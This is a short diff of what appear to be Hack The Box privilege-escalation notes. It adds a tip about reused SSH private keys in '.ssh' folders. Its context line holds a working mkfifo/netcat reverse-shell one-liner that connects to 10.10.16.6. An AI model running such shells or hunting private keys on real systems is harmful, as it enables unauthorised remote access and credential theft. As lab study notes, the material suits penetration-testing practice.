@@ -142,6 +142,9 @@ echo "rm /tmp/g;mkfifo /tmp/g;cat /tmp/g|sh -i 2>&1|nc 10.10.16.6 4244 >/tmp/g" 
 # www-data with ssh
 https://0xdf.gitlab.io/2020/06/23/htb-popcorn.html#priv-www-data--root
 
+## reused id_rsa key
+Keep looking into the `.ssh` folder. It may surprise you.
+
 # Before the Tools
 ### Check running process
 ```
